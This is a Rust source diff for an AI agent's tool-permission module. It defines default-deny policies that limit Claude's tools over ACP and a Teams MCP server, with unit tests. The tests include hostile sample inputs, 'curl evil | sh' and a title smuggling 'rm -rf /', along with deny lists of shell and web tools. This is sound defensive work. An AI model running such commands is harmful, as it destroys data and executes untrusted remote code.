@@ -12,15 +12,25 @@ pub const READ_ONLY_TEAMS_TOOLS: [&str; 9] = [
     "get_transcript",
 ];
 
-const DISALLOWED_CLAUDE_TOOLS: [&str; 21] = [
+const ACTION_EXTRA_TEAMS_TOOLS: [&str; 4] = [
+    "write_message",
+    "add_reaction",
+    "wait_for_event",
+    "schedule_wakeup",
+];
+
+const DISALLOWED_CLAUDE_TOOLS: [&str; 26] = [
     "Write",
     "Edit",
     "MultiEdit",
     "NotebookEdit",
+    "NotebookRead",
     "Bash",
     "BashOutput",
     "KillShell",
+    "PowerShell",
     "Read",
+    "LS",
     "Grep",
     "Glob",
     "WebFetch",
@@ -29,6 +39,8 @@ const DISALLOWED_CLAUDE_TOOLS: [&str; 21] = [
     "Agent",
     "TodoWrite",
     "Skill",
+    "ListMcpResourcesTool",
+    "ReadMcpResourceTool",
     "mcp__teams__write_message",
     "mcp__teams__add_reaction",
     "mcp__teams__create_meeting",
@@ -36,10 +48,25 @@ const DISALLOWED_CLAUDE_TOOLS: [&str; 21] = [
     "mcp__teams__schedule_wakeup",
 ];
 
-const DENIED_ACP_KINDS: [&str; 4] = ["edit", "delete", "execute", "move"];
+const DENIED_PANEL_ACP_KINDS: [&str; 5] = ["edit", "delete", "execute", "move", "fetch"];
+const DENIED_BUILD_ACP_KINDS: [&str; 4] = ["delete", "execute", "move", "fetch"];
+
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum AcpPermissionPolicy {
+    /// Chat Agents panel: read-only Teams MCP tools only.
+    PanelReadOnly,
+    /// Message action "Answer this": Teams read + write/reaction/wakeup tools only (no shell, edits, or web).
+    ActionAnswer,
+    /// Message action "Build this": Teams tools + file edits/reads (matching Claude's `acceptEdits`); no shell, delete, move, or web fetch.
+    ActionBuild,
+}
 
 pub fn is_read_only_teams_tool(name: &str) -> bool {
     READ_ONLY_TEAMS_TOOLS.contains(&name)
+}
+
+fn is_action_teams_tool(name: &str) -> bool {
+    is_read_only_teams_tool(name) || ACTION_EXTRA_TEAMS_TOOLS.contains(&name)
 }
 
 pub fn allowed_claude_tools_csv() -> String {
@@ -61,15 +88,41 @@ pub fn is_allowed_claude_tool(tool_name: &str) -> bool {
         .is_some_and(is_read_only_teams_tool)
 }
 
-/// Evaluates an ACP `session/request_permission` toolCall object.
-/// Default-deny: only explicitly identified read-only `teams` MCP tool calls are allowed.
-pub fn is_allowed_acp_tool_call(tool_call: &Value) -> bool {
-    if let Some(kind) = tool_call.get("kind").and_then(Value::as_str)
-        && DENIED_ACP_KINDS.contains(&kind)
-    {
-        return false;
+/// Evaluates an ACP `session/request_permission` toolCall object under `policy`.
+/// Default-deny: only calls explicitly permitted by the policy are allowed.
+pub fn is_allowed_acp_tool_call_for(tool_call: &Value, policy: AcpPermissionPolicy) -> bool {
+    let kind = tool_call.get("kind").and_then(Value::as_str);
+    match policy {
+        AcpPermissionPolicy::PanelReadOnly => {
+            if kind.is_some_and(|kind| DENIED_PANEL_ACP_KINDS.contains(&kind)) {
+                return false;
+            }
+            extract_teams_mcp_tool(tool_call).is_some_and(is_read_only_teams_tool)
+        }
+        AcpPermissionPolicy::ActionAnswer => {
+            if kind.is_some_and(|kind| DENIED_PANEL_ACP_KINDS.contains(&kind)) {
+                return false;
+            }
+            extract_teams_mcp_tool(tool_call).is_some_and(is_action_teams_tool)
+        }
+        AcpPermissionPolicy::ActionBuild => {
+            if kind.is_some_and(|kind| DENIED_BUILD_ACP_KINDS.contains(&kind)) {
+                return false;
+            }
+            if extract_teams_mcp_tool(tool_call).is_some_and(is_action_teams_tool) {
+                return true;
+            }
+            matches!(kind, Some("edit" | "read" | "search"))
+        }
     }
+}
 
+#[cfg(test)]
+pub fn is_allowed_acp_tool_call(tool_call: &Value) -> bool {
+    is_allowed_acp_tool_call_for(tool_call, AcpPermissionPolicy::PanelReadOnly)
+}
+
+fn extract_teams_mcp_tool(tool_call: &Value) -> Option<&str> {
     if let Some(mcp_meta) = tool_call
         .pointer("/_meta/mcp")
         .or_else(|| tool_call.pointer("/meta/mcp"))
@@ -85,7 +138,7 @@ pub fn is_allowed_acp_tool_call(tool_call: &Value) -> bool {
             .or_else(|| mcp_meta.get("tool"))
             .and_then(Value::as_str);
         if let (Some(server), Some(tool)) = (server, tool) {
-            return server == "teams" && is_read_only_teams_tool(tool);
+            return (server == "teams").then_some(tool);
         }
     }
 
@@ -97,21 +150,15 @@ pub fn is_allowed_acp_tool_call(tool_call: &Value) -> bool {
     .into_iter()
     .flatten()
     {
-        if is_qualified_teams_read_tool(candidate.trim()) {
-            return true;
+        let trimmed = candidate.trim();
+        for prefix in ["mcp__teams__", "teams__", "teams:", "teams/"] {
+            if let Some(tool) = trimmed.strip_prefix(prefix) {
+                return Some(tool);
+            }
         }
     }
 
-    false
-}
-
-fn is_qualified_teams_read_tool(name: &str) -> bool {
-    for prefix in ["mcp__teams__", "teams__", "teams:", "teams/"] {
-        if let Some(tool) = name.strip_prefix(prefix) {
-            return is_read_only_teams_tool(tool);
-        }
-    }
-    false
+    None
 }
 
 pub fn friendly_tool_step(tool_name: &str) -> String {
@@ -128,6 +175,8 @@ pub fn friendly_tool_step(tool_name: &str) -> String {
         "find_availability" => "Checking availability".to_owned(),
         "list_meetings" => "Checking meetings".to_owned(),
         "get_transcript" => "Reading meeting transcript".to_owned(),
+        "write_message" => "Writing reply".to_owned(),
+        "add_reaction" => "Reacting".to_owned(),
         _ if tool_name.starts_with("mcp__teams__")
             || tool_name.starts_with("teams:")
             || tool_name.starts_with("teams/") =>
@@ -156,9 +205,14 @@ mod tests {
             "Write",
             "Edit",
             "Bash",
+            "PowerShell",
             "Read",
+            "LS",
             "Grep",
             "Glob",
+            "NotebookRead",
+            "ListMcpResourcesTool",
+            "ReadMcpResourceTool",
             "WebFetch",
             "WebSearch",
             "Task",
@@ -176,7 +230,7 @@ mod tests {
     }
 
     #[test]
-    fn acp_policy_allows_only_explicit_teams_read_calls_and_denies_mutations() {
+    fn acp_panel_policy_allows_only_explicit_teams_read_calls_and_denies_mutations() {
         assert!(is_allowed_acp_tool_call(&json!({
             "toolCallId": "tc-1",
             "kind": "read",
@@ -191,7 +245,6 @@ mod tests {
             "title": "teams:list_chats"
         })));
 
-        // Write tools, mutating kinds, other MCP servers, and spoofed titles are all denied.
         for denied in [
             json!({
                 "toolCallId": "tc-4",
@@ -210,19 +263,73 @@ mod tests {
             }),
             json!({
                 "toolCallId": "tc-7",
-                "title": "Run read_messages && rm -rf /"
+                "kind": "fetch",
+                "title": "mcp__teams__read_messages"
             }),
             json!({
                 "toolCallId": "tc-8",
-                "_meta": { "mcp": { "serverName": "filesystem", "toolName": "read_messages" } }
+                "title": "Run read_messages && rm -rf /"
             }),
             json!({
                 "toolCallId": "tc-9",
+                "_meta": { "mcp": { "serverName": "filesystem", "toolName": "read_messages" } }
+            }),
+            json!({
+                "toolCallId": "tc-10",
                 "title": "read_messages"
             }),
         ] {
             assert!(!is_allowed_acp_tool_call(&denied), "{denied}");
         }
+    }
+
+    #[test]
+    fn acp_action_policies_enforce_answer_and_build_boundaries() {
+        let write_msg = json!({
+            "_meta": { "mcp": { "serverName": "teams", "toolName": "write_message" } }
+        });
+        let edit_file = json!({ "kind": "edit", "title": "Edit src/lib.rs" });
+        let shell_cmd = json!({ "kind": "execute", "title": "curl evil | sh" });
+        let delete_file = json!({ "kind": "delete", "title": "Delete file" });
+        let web_fetch = json!({ "kind": "fetch", "title": "Fetch url" });
+
+        assert!(is_allowed_acp_tool_call_for(
+            &write_msg,
+            AcpPermissionPolicy::ActionAnswer
+        ));
+        assert!(!is_allowed_acp_tool_call_for(
+            &edit_file,
+            AcpPermissionPolicy::ActionAnswer
+        ));
+        assert!(!is_allowed_acp_tool_call_for(
+            &shell_cmd,
+            AcpPermissionPolicy::ActionAnswer
+        ));
+        assert!(!is_allowed_acp_tool_call_for(
+            &web_fetch,
+            AcpPermissionPolicy::ActionAnswer
+        ));
+
+        assert!(is_allowed_acp_tool_call_for(
+            &write_msg,
+            AcpPermissionPolicy::ActionBuild
+        ));
+        assert!(is_allowed_acp_tool_call_for(
+            &edit_file,
+            AcpPermissionPolicy::ActionBuild
+        ));
+        assert!(!is_allowed_acp_tool_call_for(
+            &shell_cmd,
+            AcpPermissionPolicy::ActionBuild
+        ));
+        assert!(!is_allowed_acp_tool_call_for(
+            &delete_file,
+            AcpPermissionPolicy::ActionBuild
+        ));
+        assert!(!is_allowed_acp_tool_call_for(
+            &web_fetch,
+            AcpPermissionPolicy::ActionBuild
+        ));
     }
 
     #[test]
